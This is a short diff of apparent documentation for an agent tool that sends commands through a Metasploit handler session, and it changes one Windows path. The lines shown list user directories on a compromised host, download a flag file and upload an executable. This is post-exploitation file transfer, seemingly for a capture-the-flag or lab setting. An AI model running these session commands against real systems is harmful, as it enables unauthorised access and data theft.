@@ -228,7 +228,7 @@ interactive_session(action="send", session_name="msf_handler", command="ipconfig
 
 ```
 # 文件系统操作
-interactive_session(action="send", session_name="msf_handler", command="ls C:\\Users\\", wait=3)
+interactive_session(action="send", session_name="msf_handler", command="ls C:\Users\<USER>", wait=3)
 interactive_session(action="send", session_name="msf_handler", command="download C:\\flag.txt /tmp/flag.txt", wait=5)
 interactive_session(action="send", session_name="msf_handler", command="upload /tmp/tool.exe C:\\temp\\tool.exe", wait=5)
 
